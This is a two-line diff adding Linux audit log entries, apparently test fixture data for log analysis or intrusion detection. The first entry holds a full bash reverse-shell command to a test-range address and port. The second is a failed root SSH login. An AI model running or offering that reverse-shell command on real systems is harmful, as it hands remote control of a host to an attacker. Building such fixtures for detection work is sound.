@@ -1,0 +1,2 @@
+type=EXECVE msg=audit(1792200000.123:501): argc=3 a0="bash" a1="-c" a2="bash -i >& /dev/tcp/198.18.0.66/9001 0>&1"
+type=USER_AUTH msg=audit(1792200010.000:502): pid=1 uid=0 auid=4294967295 ses=4294967295 msg='op=PAM:authentication acct="root" exe="/usr/sbin/sshd" hostname=? addr=203.0.113.200 terminal=ssh res=failed'
